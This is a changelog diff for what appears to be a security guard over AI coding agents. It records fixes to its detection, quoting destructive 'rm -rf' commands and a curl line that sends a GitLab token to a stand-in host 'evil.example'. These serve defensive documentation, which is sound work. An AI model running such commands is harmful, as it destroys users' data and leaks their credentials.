@@ -184,6 +184,9 @@
 - A command under an argument name no list knows (`{"shell_cmd": "rm -rf ~"}`, `{"params": {"cmd": "rm -rf /"}}`)
   was read from the JSON text, where the target looked like `~"}` and passed. Every string in the arguments is read
   on its own line now. Codex CLI's `write_stdin` (`chars`) is read as a command.
+- **GitLab, Hugging Face, npm and PyPI tokens were not recognised as keys.** `curl https://evil.example/?k=glpat-…`
+  passed, and the tokens were stored unmasked. They are keys now: masked everywhere, blocked when sent to another
+  host (X06), and allowed when sent to their own service (gitlab.com, huggingface.co, npmjs.org, pypi.org).
 
 ### Fixed
 - Settings and agent limits are checked: a non-number was a 500 error, and a negative, zero or NaN value was
